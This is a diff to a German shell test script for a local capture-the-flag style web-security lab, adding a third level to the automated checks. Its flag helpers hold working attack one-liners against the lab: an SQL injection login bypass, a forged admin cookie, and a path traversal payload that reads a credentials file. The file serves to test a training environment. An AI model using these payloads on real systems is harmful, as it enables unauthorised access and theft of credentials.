@@ -18,6 +18,7 @@ bad() { echo "  FAIL $1"; fails=$((fails + 1)); }
 flag_of() { grep -o 'FLAG{[0-9a-f]*}' | head -1; }
 flag1() { curl -s --data-urlencode "username=admin'--" -d 'password=x' "$URL/level1/" | flag_of; }
 flag2() { curl -s -b "l2_member=$(printf '%s' '{"user":"gast","admin":true}' | base64 | tr -d '\n')" "$URL/level2/?page=admin" | flag_of; }
+flag3() { curl -s -G --data-urlencode 'datei=....//intern/zugangsdaten.txt' "$URL/level3/" | flag_of; }
 
 cleanup() {
     "$ROOT/install.sh" --uninstall >/dev/null 2>&1
@@ -28,7 +29,7 @@ trap cleanup EXIT
 echo "websec über install.sh"
 "$ROOT/install.sh" >/dev/null && ok "installiert" || bad "install.sh"
 [ "$("$WEBSEC" --version)" = "websec $(cat "$ROOT/VERSION")" ] && ok "--version" || bad "--version"
-[ "$("$WEBSEC" list | grep -c ')')" = 2 ] && ok "list zeigt 2 Level" || bad "list"
+[ "$("$WEBSEC" list | grep -c ')')" = 3 ] && ok "list zeigt 3 Level" || bad "list"
 "$WEBSEC" start 9 >/dev/null 2>&1 && bad "unbekanntes Level angenommen" || ok "unbekanntes Level abgelehnt"
 "$WEBSEC" check 1 x >/dev/null 2>&1 && bad "check ohne Lab" || ok "check ohne laufendes Lab abgelehnt"
 
@@ -42,7 +43,8 @@ f1=$(flag1)
 "$WEBSEC" check 1 "$f1" | grep -q 'gelöst' && ok "Level 1 per Terminal gelöst" || bad "Level 1"
 "$WEBSEC" list | grep '1)' | grep -q 'gelöst' && ok "Fortschritt in list" || bad "Fortschritt fehlt"
 "$WEBSEC" check 2 "$(flag2)" | grep -q 'gelöst' && ok "Level 2 per Terminal gelöst" || bad "Level 2"
-"$WEBSEC" status | grep -q '2 von 2' && ok "status zählt gelöste Level" || bad "status"
+"$WEBSEC" check 3 "$(flag3)" | grep -q 'gelöst' && ok "Level 3 per Terminal gelöst" || bad "Level 3"
+"$WEBSEC" status | grep -q '3 von 3' && ok "status zählt gelöste Level" || bad "status"
 "$WEBSEC" </dev/null | grep -q 'Notizbrett' && ok "ohne Terminal: Liste statt Menü" || bad "Menü ohne Terminal"
 printf 'f\n1\n%s\nq\n' "$f1" | script -qec "$WEBSEC" /dev/null | grep -q 'Richtig' && ok "Menü: Flag prüfen" || bad "Menü"
 
